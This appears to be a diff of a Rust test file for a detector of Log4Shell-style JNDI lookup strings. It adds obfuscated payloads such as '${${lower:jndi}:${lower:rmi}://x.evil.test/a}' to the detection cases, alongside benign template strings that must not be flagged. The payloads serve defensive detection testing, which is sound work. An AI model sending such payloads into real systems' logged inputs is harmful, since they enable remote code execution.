@@ -69,7 +69,7 @@ fn lookups_of_log4j() {
     assert_found(&[
         "${jndi:ldap://x.evil.test/a}", "admin${jndi:dns://x.evil.test}", "${jndi:${lower:l}${lower:d}a${lower:p}://x.evil.test/a}",
         "${${::-j}${::-n}${::-d}${::-i}:ldap://x.evil.test/a}", "${${env:NONE:-j}ndi:rmi://x.evil.test/a}", "${${lower:J}ndi:ldap://x.evil.test/a}",
-        "${${upper:j}${upper:n}di:ldap://x.evil.test/a}", "${JNDI:LDAP://x.evil.test/a}", "${${sys:x:-j}${date:n:-n}di:ldap://x.evil.test}",
+        "${${upper:j}${upper:n}di:ldap://x.evil.test/a}", "${JNDI:LDAP://x.evil.test/a}", "${${lower:jndi}:${lower:rmi}://x.evil.test/a}", "${${env:X:-jndi}:ldap://x.evil.test/a}", "${${sys:x:-j}${date:n:-n}di:ldap://x.evil.test}",
     ]);
 }
 
@@ -88,7 +88,7 @@ fn templates_and_code_that_people_write_are_text() {
         "{% for x in items %}{{ x|lower }}{% endfor %}", "{% if user.is_admin %}yes{% endif %}", "${data.constructor.name}(${data.length})", "${java.io.tmpdir}/x",
         "${java.version}", "${PORT:-8}", "${1:-y}", "${env:HOME}", "${env:LEVEL:-info}", "${lower:NAME}", "the jndi: prefix", "rg {{[--passthru|--passthrough]}}", "{{66+99|2^4|6 feet to cm|...}}", "#setup\nimport os\nos.system('aplay x.wav')", "# set the name\nx.__init__()",
         "<%= link_to 'Home', root_path %>", "<% if (a) { %>b<% } %>", "* { margin: 0 }", "*{color:red}", "${process.env.HOME}", "it''s {{ok}}", "a{{b}}'c'+'d'",
-        "{{ 'it''s' }}", "+39 02 {{phone}}", "{% set foo = 'foo' ~ 'bar' %}", "got #{@io.read(10).inspect}", "#{x ? \"bundle exec \" : \"\"}rbs", "${5 * 60 * 1000} (5 minutes)", "[#assignment] {{x}}",
+        "{{ 'it''s' }}", "+39 02 {{phone}}", "${theme === 'system' ? 'auto' : theme}", "{% if message['role'] == 'system' %}", "${roles.includes('system')}", "${process.env.TO_ADDRESS}", "{% set foo = 'foo' ~ 'bar' %}", "got #{@io.read(10).inspect}", "#{x ? \"bundle exec \" : \"\"}rbs", "${5 * 60 * 1000} (5 minutes)", "[#assignment] {{x}}",
     ] {
         assert!(!is_found(text), "{text:?}");
     }
